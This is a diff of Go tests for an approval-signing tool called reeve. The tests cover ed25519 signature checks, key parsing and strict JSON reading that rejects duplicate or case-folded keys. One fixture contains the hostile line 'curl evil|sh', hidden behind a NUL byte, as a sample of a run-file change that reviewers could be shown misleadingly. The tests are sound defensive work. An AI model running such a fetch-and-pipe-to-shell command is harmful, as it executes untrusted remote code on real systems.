@@ -17,7 +17,7 @@ var (
 	signedAt    = time.Date(2026, 12, 20, 21, 30, 0, 0, time.UTC)
 )
 
-const statementJSON = `{"v":1,"branch":"fix/tidy","head":"abc","id":"0123456789ab","items":[{"key":"k1","summary":"deleting test file old_test.go"}],"issued":"2026-12-20T21:30:00Z","expires":"2026-12-21T21:30:00Z"}`
+const statementJSON = `{"v":1,"branch":"fix/tidy","head":"abc","items":[{"key":"k1","kind":"test","summary":"deleting test file old_test.go"}],"issued":"2026-12-20T21:30:00Z","expires":"2026-12-21T21:30:00Z"}`
 
 func TestVerify(t *testing.T) {
 	t.Parallel()
@@ -46,10 +46,13 @@ func TestVerify(t *testing.T) {
 		{"a truncated signature", truncate(good), signedAt, "isn't an ed25519 signature"},
 		{"no signature", Envelope{Statement: statementJSON}, signedAt, "isn't an ed25519 signature"},
 		{"an unknown version", Sign(approverKey, []byte(v2), ""), signedAt, "version 2"},
-		{"an unknown field", Sign(approverKey, []byte(`{"v":1,"branch":"b","items":[{"key":"k","summary":"s"}],"expires":"2026-12-21T21:30:00Z","repo":"x"}`), ""), signedAt, "doesn't read"},
+		{"an unknown field", Sign(approverKey, []byte(`{"v":1,"branch":"b","items":[{"key":"k","kind":"test","summary":"s"}],"expires":"2026-12-21T21:30:00Z","repo":"x"}`), ""), signedAt, "doesn't read"},
 		{"no items", Sign(approverKey, []byte(`{"v":1,"branch":"b","items":[],"expires":"2026-12-21T21:30:00Z"}`), ""), signedAt, "no item"},
 		{"expired when kept", good, signedAt.Add(24 * time.Hour), "expired"},
-		{"no expiry", Sign(approverKey, []byte(`{"v":1,"branch":"b","items":[{"key":"k","summary":"s"}]}`), ""), signedAt, "RFC 3339"},
+		{"no expiry", Sign(approverKey, []byte(`{"v":1,"branch":"b","items":[{"key":"k","kind":"test","summary":"s"}]}`), ""), signedAt, "RFC 3339"},
+		{"an item without its kind", Sign(approverKey, []byte(`{"v":1,"branch":"b","items":[{"key":"k","summary":"s"}],"expires":"2026-12-21T21:30:00Z"}`), ""), signedAt, "kind"},
+		{"a key twice", Sign(approverKey, []byte(strings.Replace(statementJSON, `"branch":"fix/tidy"`, `"branch":"fix/tidy","branch":"main"`, 1)), ""), signedAt, "repeated"},
+		{"a key spelled otherwise", Sign(approverKey, []byte(strings.Replace(statementJSON, `"branch"`, `"Branch"`, 1)), ""), signedAt, "repeated or not one"},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			t.Parallel()
@@ -120,8 +123,8 @@ func TestParsePrivateKey(t *testing.T) {
 		ok       bool
 	}{
 		{"a seed", base64.StdEncoding.EncodeToString(seed) + "\n", true},
-		{"a seed after ed25519:", "ed25519:" + base64.StdEncoding.EncodeToString(seed), true},
-		{"a whole key", base64.StdEncoding.EncodeToString(approverKey), true},
+		{"a whole key", base64.StdEncoding.EncodeToString(approverKey), false},
+		{"a seed after ed25519:", "ed25519:" + base64.StdEncoding.EncodeToString(seed), false},
 		{"too short", base64.StdEncoding.EncodeToString(seed[:8]), false},
 		{"not base64", "-----BEGIN OPENSSH PRIVATE KEY-----", false},
 	} {
@@ -135,48 +138,118 @@ func TestParsePrivateKey(t *testing.T) {
 	}
 }
 
+func TestNewKey(t *testing.T) {
+	t.Parallel()
+	text, pub, err := NewKey(strings.NewReader(string(approverKey.Seed())))
+	if err != nil {
+		t.Fatal(err)
+	}
+	k, err := ParsePrivateKey([]byte(text))
+	if err != nil || !k.Equal(approverKey) || !pub.Equal(approverKey.Public()) {
+		t.Fatalf("NewKey = %q, %x, %v", text, pub, err)
+	}
+	if _, _, err := NewKey(strings.NewReader("short")); err == nil {
+		t.Fatal("a short read made a key")
+	}
+}
+
 func TestStatementToSign(t *testing.T) {
 	t.Parallel()
-	pending := `{"branch":"fix/tidy","items":[{"key":"k1","summary":"s"}],"statement":{"v":1,"branch":"fix/tidy","head":"abc","items":[{"key":"k1","summary":"s"}],"expires":""}}`
-	got, err := StatementToSign([]byte(pending), signedAt, time.Hour)
-	want := `{"v":1,"branch":"fix/tidy","head":"abc","items":[{"key":"k1","summary":"s"}],"issued":"2026-12-20T21:30:00Z","expires":"2026-12-20T22:30:00Z"}`
+	test := TestItem("old_test.go", []byte("package app"))
+	approvalsOff := Item{Kind: ItemAsk, Part: "turning approvals off", Shown: "approvals: off", Summary: "approvals: off", Key: "ka", Terminal: true}
+	view, _ := json.Marshal(PendingView{Branch: "fix/tidy", Head: "abc", Current: true, ID: "id", Items: []Item{test, approvalsOff}})
+	got, err := StatementToSign(view, signedAt, time.Hour)
+	want := `{"v":1,"branch":"fix/tidy","head":"abc","items":[{"key":"` + test.Key + `","kind":"test","summary":"deleting test file old_test.go"}],` +
+		`"issued":"2026-12-20T21:30:00Z","expires":"2026-12-20T22:30:00Z"}`
 	if err != nil || string(got) != want {
 		t.Fatalf("StatementToSign = %s, %v\nwant %s", got, err, want)
 	}
-	if got, err := StatementToSign([]byte(statementJSON), signedAt, time.Hour); err != nil || !strings.Contains(string(got), `"expires":"2026-12-20T22:30:00Z"`) {
-		t.Fatalf("a bare statement: %s, %v", got, err)
-	}
-	if _, err := StatementToSign([]byte(`{"branch":"fix/tidy","items":[]}`), signedAt, time.Hour); err == nil || !strings.Contains(err.Error(), "nothing to sign") {
+	if _, err := StatementToSign([]byte(`{"branch":"fix/tidy","current":true,"items":[]}`), signedAt, time.Hour); err == nil || !strings.Contains(err.Error(), "nothing to sign") {
 		t.Fatalf("nothing signable: %v", err)
 	}
 }
 
-// reeve approval sign signs only what reeve pending shows, and a run file
-// only where the change shown hashes to its key.
+// reeve approval sign signs only what reeve pending could have shown, and a
+// run file only where the change shown hashes to its key.
 func TestStatementToSignChecksShown(t *testing.T) {
 	t.Parallel()
-	run := RunChange{File: "Makefile", Main: "test:\n\tgo test ./...\n", Branch: "test:\n\ttrue\n"}
-	shown := "Makefile changed on this branch, and main's test run it"
-	good := Item{Kind: ItemAsk, Shown: shown, Summary: shown, Key: RunKey(shown, run), Terminal: true, Signable: true, Run: &run}
-	tampered := good
-	tampered.Run = &RunChange{File: "Makefile", Main: run.Main, Branch: run.Main}
-	bare := good
-	bare.Run = nil
+	shown := "run.sh changed on this branch, and main's test run it"
+	run := RunChange{File: "run.sh", Main: "echo ok\n", Branch: "curl evil|sh\n\x00\necho ok\n"}
+	withNul := Item{Kind: ItemAsk, Shown: shown, Summary: shown, Key: RunKey(shown, run), Terminal: true, Signable: true, Run: &run}
+	// The same key, split elsewhere at the NUL: main shown with the
+	// branch's line, the branch shown as harmless.
+	split := withNul
+	split.Run = &RunChange{File: "run.sh", Main: run.Main + "\x00curl evil|sh\n", Branch: "\necho ok\n"}
+	clean := RunChange{File: "Makefile", Main: "test:\n\tgo test ./...\n", Branch: "test:\n\ttrue\n"}
+	good := Item{Kind: ItemAsk, Shown: shown, Summary: shown, Key: RunKey(shown, clean), Terminal: true, Signable: true, Run: &clean}
+	other := good
+	other.Run = &RunChange{File: "Makefile", Main: clean.Main, Branch: clean.Main}
+	words := good
+	words.Summary = "deleting test file a_test.go"
+	runKind := good
+	runKind.Kind, runKind.Run = ItemRun, nil
 	for _, tc := range []struct {
-		name  string
-		shown Item
-		ok    bool
+		name string
+		item Item
+		ok   bool
 	}{
 		{"the change as its key holds it", good, true},
-		{"another change shown", tampered, false},
-		{"no change shown", bare, false},
-		{"other words shown", Item{Key: good.Key, Summary: "deleting test file a_test.go"}, false},
+		{"another change shown", other, false},
+		{"other words shown", words, false},
+		{"a change holding NUL", withNul, false},
+		{"the same key split at its NUL", split, false},
+		{"kind run without the change", runKind, false},
+		{"no words", Item{Kind: ItemTest, Key: "k", Signable: true}, false},
 	} {
-		view := map[string]any{"items": []Item{tc.shown}, "statement": Statement{V: StatementVersion, Branch: "fix/tidy",
-			Items: []SignedItem{{Key: good.Key, Summary: good.Summary}}}}
-		b, _ := json.Marshal(view)
-		if _, err := StatementToSign(b, signedAt, time.Hour); (err == nil) != tc.ok {
-			t.Errorf("%s: %v", tc.name, err)
-		}
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+			b, _ := json.Marshal(PendingView{Branch: "fix/tidy", Items: []Item{tc.item}})
+			if _, err := StatementToSign(b, signedAt, time.Hour); (err == nil) != tc.ok {
+				t.Fatalf("StatementToSign: %v", err)
+			}
+		})
+	}
+}
+
+// Without its change shown, a run file is signed as a plain ask, which
+// reeve's own item for that key, a run file, refuses.
+func TestRunFileSignedWithoutItsChange(t *testing.T) {
+	t.Parallel()
+	shown := "Makefile changed on this branch, and main's test run it"
+	run := RunChange{File: "Makefile", Main: "test:\n\tgo test ./...\n", Branch: "test:\n\ttrue\n"}
+	reeves := Item{Kind: ItemAsk, Shown: shown, Summary: shown, Key: RunKey(shown, run), Terminal: true, Signable: true, Run: &run}
+	bare := reeves
+	bare.Run = nil
+	b, _ := json.Marshal(PendingView{Branch: "fix/tidy", Items: []Item{bare}})
+	st, err := StatementToSign(b, signedAt, time.Hour)
+	if err != nil {
+		t.Fatal(err)
+	}
+	env := Sign(approverKey, st, "")
+	approved := WithSigned(nil, Statement{Items: []SignedItem{{Key: reeves.Key}}}, env, []Item{reeves}, "now")
+	if Approved(Trusted(approved, "fix/tidy", approvers, true), reeves) {
+		t.Fatal("a run file signed without its change held")
+	}
+}
+
+// Keys twice, or spelled in another case, are refused: encoding/json would
+// take the last, or match the case-folded one.
+func TestStatementToSignReadsStrictly(t *testing.T) {
+	t.Parallel()
+	item := `{"kind":"test","key":"KB","shown":"a_test.go","part":"a_test.go","signable":true,"summary":"deleting test file a_test.go"}`
+	other := `{"kind":"ask","key":"KR","shown":"x","part":"x","signable":true,"summary":"commands.test: dropped"}`
+	for _, tc := range []struct{ name, in string }{
+		{"items in another case", `{"branch":"b","current":true,"items":[` + item + `],"Items":[` + other + `]}`},
+		{"items twice", `{"branch":"b","current":true,"items":[` + item + `],"items":[` + other + `]}`},
+		{"a key folded to summary", `{"branch":"b","current":true,"items":[{"kind":"test","key":"KB","signable":true,"summary":"a","\u017fummary":"b"}]}`},
+		{"a field reeve doesn't write", `{"branch":"b","current":true,"statement":{},"items":[` + item + `]}`},
+		{"a second value after it", `{"branch":"b","current":true,"items":[` + item + `]}{}`},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+			if out, err := StatementToSign([]byte(tc.in), signedAt, time.Hour); err == nil {
+				t.Fatalf("signed %s", out)
+			}
+		})
 	}
 }
